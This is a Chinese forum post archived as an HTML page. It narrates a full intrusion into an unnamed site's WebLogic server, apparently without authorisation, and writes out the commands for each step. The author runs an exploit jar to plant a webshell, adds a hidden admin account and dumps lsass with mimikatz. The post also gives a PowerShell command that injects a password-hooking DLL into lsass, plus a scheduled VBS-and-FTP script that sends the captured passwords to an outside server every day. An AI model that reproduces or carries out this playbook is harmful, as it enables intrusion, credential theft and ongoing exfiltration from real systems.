@@ -1,0 +1,204 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>Weblogic引发的血案</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>Weblogic引发的血案</h1>
+
+<div class="meta">
+
+作者：Hone老帅
+
+<br>
+
+发布时间：2018-03-30 10:15:11
+
+<br>
+
+浏览：9241
+
+&nbsp;&nbsp;
+
+评论：44
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">Weblogic引发的血案</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2018-03-30 10:15:11</span>
+<span class="meta_comments"><a href="articles-44939.html#comments">44</a></span>
+                        <span class="meta_author"><a href="members-profile-12130.html" title="Hone老帅" rel="author" class="article-meta-data"><i class="fa fa-user"></i>Hone老帅</a></span>
+                        <span class="meta_eyes">9241</span>
+                        <span class="meta_thumbs_up">2</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+<font size="5"><strong>漏洞验证与利用</strong></font><br>
+在某次测试中发现了某某站点开了7001端口的Weblogic服务<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1803/1803301006680f323c9c3784ed.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1803/1803301006680f323c9c3784ed.png" class="size-full visible animated" width="480px"></a></div><br>
+运用payload向其写入shell。<br>
+java -jar WebLogic_Wls-Wsat_RCE_Exp.jar http://xxx.xxx.xxx:7001 abc.jsp<br>
+成功后会显示一个shell地址：http://xxx.xxx.xxx:7001/bea_wls_internal/abc.jsp?password=secfree&amp;command=whoami<br>
+这里请无视（xxx）<br>
+<br>
+<font size="5"><strong>信息收集</strong></font><br>
+访问shell地址执行命令，获取机子信息：<br>
+whoami --&gt;xxx\admin<br>
+ipconfig --&gt;公网地址<br>
+sysinfo --&gt;win2008x64 R2 EN 工作组 257个补丁<br>
+net localgroup administrators --&gt; 得知当前用户（admin）是管理组<br>
+tasklist --&gt;杀软卡巴斯基（avp.exe）<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1803/18033010089abfcc27b2ef9c8a.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1803/18033010089abfcc27b2ef9c8a.png" class="size-full visible animated" width="480px"></a></div><br>
+执行netstat -ano看下端口，发现没有开启3389端口。但这不是绝对的，有些可爱的管理员会把3389端口改成别的端口，进行远程链接。所以要想知道真正的远程端口链接是多少需执行tasklist /svc命令，查看svchost.exe对应的TermService的pid<br>
+该目标机为：<br>
+svchost.exe&nbsp;&nbsp;3788 TermService<br>
+查看对应的PID，得知远程链接端口为39800<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1803/180330100914b8eabecdfd5ae3.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1803/180330100914b8eabecdfd5ae3.png" class="size-full visible animated" width="480px"></a></div><br>
+<font size="5"><strong>攻击</strong></font><br>
+net user admin1 Qww123!/add&amp;net localgoup administrators admin1 /add<br>
+链接远程端口之！<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1803/1803301010c60e1901242f1225.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1803/1803301010c60e1901242f1225.png" class="size-full visible animated" width="480px"></a></div><br>
+emmm什么时候冒出了一个熊猫卫士清理工具？？<br>
+好吧。<br>
+这杀软环境挺让人绝望的，光是卡巴就够呛还来个熊猫帮手<br>
+较新版本的卡巴对lsass进程全面封锁，进程是动不了的，但幸运的是，该机子的卡巴是旧版本，而且病毒库也不更新，得利于管理员的懒惰，成功将它的lsass进程创建为转储文件lsass.DMP，并把它拖回本地dump<br>
+mimikatz获取到管理员密码<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1803/18033010110db93eecc4d4b672.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1803/18033010110db93eecc4d4b672.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<font size="5"><strong>巩固</strong></font><br>
+都已经拿到管理员密码了，你还想怎样？没错，我不仅要拿你的密码，就算你修改新的密码，我也要知道！<br>
+准备HookPasswordChange.dll和Invoke-ReflectivePEInjection.ps1文件，然后运行该powershell脚本将dll注入到lsass进程中。利用方法文章结束后有相关链接<br>
+将准备好的文件丢进目标机子，执行命令：<br>
+powershell –exec bypass –Command "&amp; {Import-Module 'C:\Invoke-ReflectivePEInjection.ps1';Invoke-ReflectivePEInjection -PEPath C:\HookPasswordChange.dll –procname lsass}" <br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1803/1803301012a5e00560d8c0bece.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1803/1803301012a5e00560d8c0bece.png" class="size-full visible animated" width="480px"></a></div><br>
+成功安装，当管理员修改密码的时候会记录下新的密码，且以文本的形式保存在c:\windows\temp\passwords.txt<br>
+因为管理员没有这么快改密码，所以自己就创建一个管理员用户，并修改密码做测试<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1803/180330101270223daa6c560232.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1803/180330101270223daa6c560232.png" class="size-full visible animated" width="480px"></a></div><br>
+OK，没问题<br>
+<br>
+<font size="5"><strong>传输</strong></font><br>
+实际过程中如果管理员修改了密码，我们是要将passwords.txt传送出来的。<br>
+方法有很多，这里就用个简单的FTP上传文件的方式，将文件发送到FTP服务器<br>
+将VBS脚本放到任务计划书里，按时执行，VBS代码如下：<br>
+Set ws = CreateObject("Wscript.Shell")<br>
+ws.run "cmd /c ftp -s:E:\xxx\ftp.txt",vbhide<br>
+ftp.txt内容为：<br>
+open xxx.xxx.xxx.xxx<br>
+ppp<br>
+123456<br>
+put c:\windows\temp\passwords.txt<br>
+bye<br>
+继续忽略xxx<br>
+是，目标机子运行FTP xxx.xxx.xxx.xxx（xxx为FTP服务器的IP）报错：访问被拒绝<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1803/1803301013c778951503351638.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1803/1803301013c778951503351638.png" class="size-full visible animated" width="480px"></a></div><br>
+可能是卡巴惹的祸吧，没有深究，自己上传上ftp.exe上去运行<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1803/18033010142192500c5896e283.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1803/18033010142192500c5896e283.png" class="size-full visible animated" width="480px"></a></div><br>
+成功链接到FTP服务器<br>
+在任务计划书里定时一天发送一次，搞定。<br>
+<br>
+<font size="5"> <strong>相关链接</strong></font><br>
+WebLogic Payload:https://github.com/iBearcat/Oracle-WebLogic-CVE-2017-10271<br>
+HookPasswordChange:http://wooyun.jozxing.cc/static/drops/tips-13079.html<br>
+TCV=1<br>
+T00ls的makdown功能真心不好用啊！各位看官可到个人博客阅读。<br>
+个人博客：http://hone.cool/</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/01/21/30_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-12130.html"><span>Hone老帅</span></a><span class="posts">17篇文章</span><span class="posts">432篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
